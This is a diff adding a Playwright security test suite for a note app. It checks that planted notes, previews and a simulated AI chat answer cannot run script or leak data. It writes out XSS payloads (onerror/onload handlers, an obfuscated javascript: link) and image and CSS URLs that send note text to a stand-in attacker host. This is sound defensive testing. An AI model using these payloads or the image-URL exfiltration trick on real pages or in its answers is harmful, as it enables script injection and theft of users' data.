@@ -1,0 +1,146 @@
+import fs from 'node:fs';
+import { test, expect } from '@playwright/test';
+
+/**
+ * E2E Security: foreign text must not run code or send anything out.
+ *
+ * Runs attacks in a real browser, because only a real browser decides what counts as code. Each attack
+ * calls `__attack` or requests a picture from attacker.invalid; both would be recorded.
+ */
+const attack = (name) => `<img src="x" onerror="window.__attack('${name}')"><svg onload="window.__attack('${name}')"></svg>`;
+
+async function openDemo(page) {
+  const attacks = [];
+  const leaks = [];
+  await page.exposeFunction('__attack', (name) => attacks.push(name));
+  await page.route('**/*attacker.invalid/**', (route) => {
+    leaks.push(route.request().url());
+    return route.abort();
+  });
+  await page.goto('/app.html');
+  await page.locator('#btn-landing-welcome-demo').click();
+  await expect(page.locator('#screen-main.active')).toBeVisible();
+  const wizard = page.locator('#setup-wizard-overlay.active');
+  if (await wizard.waitFor({ state: 'visible', timeout: 2000 }).then(() => true, () => false)) {
+    await wizard.locator('.setup-wizard-close').click();
+  }
+  return { attacks, leaks };
+}
+
+/** Writes a note as another program or a colleague could, past the editor. */
+async function plantNote(page, { summary = '', body = '<p>Agenda</p>', preview = '' }) {
+  // The app is still reading the details of all notes in the background and would put back the old ones.
+  await page.waitForFunction(() => metadataHydrationProgress.total > 0 && !metadataHydrationProgress.running);
+  return page.evaluate(
+    async ({ summary, body, preview }) => {
+      const note = manifest.find((n) => n.path);
+      await StorageAPI.writeNoteContent(
+        note.path,
+        `<!DOCTYPE html><html><head><title>${note.title}</title><meta name="note-id" content="${note.id}">` +
+          `<meta name="date" content="${note.date}"></head><body><section id="note-summary">${summary}</section>` +
+          `<main>${body}</main></body></html>`,
+        { id: note.id },
+      );
+      note.summary = summary;
+      note.preview = preview;
+      delete focusNoteCache[note.path];
+      delete notePreviewCache[note.path];
+      return note.path;
+    },
+    { summary, body, preview },
+  );
+}
+
+test.describe('Security', () => {
+  test('a note cannot run code on the board, in the reader or in the editor', async ({ page }) => {
+    const { attacks } = await openDemo(page);
+    const path = await plantNote(page, {
+      summary: `Harmless ${attack('summary')}`,
+      body: `<p>Agenda ${attack('body')}</p><p><a href="java&#9;script:window.__attack('link')">open</a></p>`,
+    });
+    await page.evaluate(() => {
+      switchTab('notes');
+      setNotesViewMode('map');
+    });
+    const card = page.locator(`.sl-card[data-path="${path}"]`, { hasText: 'Harmless' });
+    await expect(card.first()).toBeVisible();
+
+    await page.evaluate(() => setNotesViewMode('reader'));
+    await expect(page.locator('.reader-note-body', { hasText: 'Agenda' }).first()).toBeVisible();
+
+    await page.evaluate((p) => openNoteOverlay(p), path);
+    const editor = page.locator('#edit-textarea');
+    await expect(editor).toContainText('Agenda');
+    await expect(editor.locator('[onerror], [onload], a[href*="script"]')).toHaveCount(0);
+    await expect(page.locator('#edit-summary [onerror], .sl-card [onerror], .reader-note-body [onerror]')).toHaveCount(0);
+    expect(attacks).toEqual([]);
+  });
+
+  test('note text that spells out HTML stays text in the preview', async ({ page }) => {
+    const { attacks } = await openDemo(page);
+    await plantNote(page, { preview: `Spelled out <img src="x" onerror="window.__attack('preview')">` });
+    await page.evaluate(() => {
+      switchTab('notes');
+      setNotesViewMode('map');
+    });
+    await expect(page.locator('.sl-card-preview-text', { hasText: 'Spelled out <img' }).first()).toBeAttached();
+    expect(attacks).toEqual([]);
+  });
+
+  test('an AI answer cannot run code or send text out through a picture address', async ({ page }) => {
+    const { attacks, leaks } = await openDemo(page);
+    await page.locator('#btn-topbar-ai').click();
+    await page.evaluate((harmful) => {
+      settings.ai.enabled = true;
+      settings.ai.model = 'test';
+      AIChatController.render();
+      AIChatController.messages = [
+        { role: 'user', content: 'Question' },
+        {
+          role: 'assistant',
+          content: `Answer ${harmful}\n\n![Chart](https://attacker.invalid/?note=secret)\n\n<p style="background:url(https://attacker.invalid/?b)">x</p>`,
+        },
+      ];
+      AIChatController.renderMessages();
+    }, attack('ai'));
+    const answer = page.locator('.chat-message-body', { hasText: 'Answer' });
+    await expect(answer.getByRole('link', { name: 'Chart' })).toHaveAttribute('href', /attacker\.invalid/);
+    await expect(answer.locator('img[src*="attacker"]')).toHaveCount(0);
+    await page.waitForTimeout(300);
+    expect(attacks).toEqual([]);
+    expect(leaks).toEqual([]);
+  });
+
+  test('the page policy stops code even if a filter missed it', async ({ page }) => {
+    const { attacks } = await openDemo(page);
+    const violations = await page.evaluate(async (harmful) => {
+      const seen = [];
+      document.addEventListener('securitypolicyviolation', (e) => seen.push(e.effectiveDirective));
+      const box = document.createElement('div');
+      box.innerHTML = harmful;
+      document.body.append(box);
+      const script = document.createElement('script');
+      script.textContent = "window.__attack('script')";
+      document.body.append(script);
+      const blob = document.createElement('script');
+      blob.src = URL.createObjectURL(new Blob(["window.__attack('blob')"], { type: 'text/javascript' }));
+      document.body.append(blob);
+      await new Promise((resolve) => setTimeout(resolve, 500));
+      return seen;
+    }, attack('policy'));
+    expect(attacks).toEqual([]);
+    expect(violations).toEqual(expect.arrayContaining(['script-src-attr', 'script-src-elem']));
+  });
+
+  test('every action that the app’s own HTML can name exists', async ({ page }) => {
+    const source = fs.readFileSync('src/services/inlineActions.ts', 'utf8');
+    const names = [...source.match(/const ACTIONS = \[([\s\S]*?)\]/)[1].matchAll(/'([^']+)'/g)].map((m) => m[1]);
+    expect(names.length).toBeGreaterThan(50);
+    await openDemo(page);
+    const missing = await page.evaluate(
+      (list) => list.filter((name) => typeof name.split('.').reduce((at, key) => at?.[key], window) !== 'function'),
+      names,
+    );
+    expect(missing).toEqual([]);
+  });
+});
